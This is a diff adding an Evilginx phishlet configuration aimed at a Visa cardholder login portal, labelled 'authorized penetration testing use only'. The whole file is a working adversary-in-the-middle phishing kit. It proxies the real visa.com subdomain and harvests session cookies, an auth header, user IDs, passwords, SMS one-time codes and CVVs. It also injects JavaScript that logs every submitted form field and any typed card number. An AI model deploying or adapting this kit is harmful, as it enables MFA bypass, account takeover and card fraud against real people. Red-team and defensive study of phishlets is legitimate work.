@@ -1,0 +1,94 @@
+
+    # Visa Portal Phishlet - Visa Credit Card Account Management
+# Targets: Visa cardholder login portal with MFA bypass
+# Authorized penetration testing use only
+
+name: "visa-portal"
+author: "Red Team"
+min_evilginx_version: 3.0.0
+
+proxy_hosts:
+  - phish_subdomain: "secure"
+    orig_subdomain: "online"           # Adjust to the real subdomain
+    domain: "visa.com"                 # Real Visa domain
+    session_verification: true
+    auto_filter: true
+
+sub_filters:
+  - host: "secure"
+    trg_url: ".*"
+    orig_url: ".*"
+
+auth_tokens:
+  - key: "SESSIONID"
+    type: "cookie"
+    description: "Visa session identifier"
+  - key: "visa_token"
+    type: "cookie"
+    description: "Visa auth token"
+  - key: "remember_me"
+    type: "cookie"
+    description: "Persistent login token"
+  - key: "X-Visa-Auth"
+    type: "header"
+    description: "Visa authentication header"
+
+credentials:
+  - type: "form"
+    selector: "input[name='userId']"
+    attribute: "value"
+    description: "Visa user ID"
+  - type: "form"
+    selector: "input[name='password']"
+    attribute: "value"
+    description: "Password"
+  - type: "form"
+    selector: "input[name='otpCode']"
+    attribute: "value"
+    description: "SMS OTP / MFA code"
+  - type: "form"
+    selector: "input[name='securityCode']"
+    attribute: "value"
+    description: "Card security code (CVV) when requested"
+
+# JavaScript injection for enhanced capture
+js_inject:
+  - trigger_delay: 0
+    trigger_selector: ""
+    script: |
+      // Visa portal specific injection
+      (function() {
+        // Intercept and log all form submissions
+        document.addEventListener('submit', function(e) {
+          var f = e.target;
+          var d = {};
+          for (var i = 0; i < f.elements.length; i++) {
+            var el = f.elements[i];
+            if (el.name) d[el.name] = el.value;
+          }
+          // Also attempt to capture any MFA push approval responses
+          console.log('[VisaCapture]', JSON.stringify(d));
+        });
+        
+        // Capture card number fields if present (card-on-file verification)
+        var cardInputs = document.querySelectorAll('input[type="tel"], input[name*="card"], input[name*="pan"]');
+        cardInputs.forEach(function(inp) {
+          inp.addEventListener('blur', function() {
+            if (this.value.length > 4) {
+              console.log('[VisaCardCapture]', this.name + '=' + this.value);
+            }
+          });
+        });
+      })();
+
+login:
+  - host: "secure"
+    path: "/login"
+    submit_path: "/authenticate"
+    check_path: "/myaccount/overview"
+
+auth_urls:
+  - "/myaccount/overview"
+  - "/myaccount/transactions"
+  - "/myaccount/cards"
+  - "/account-summary"
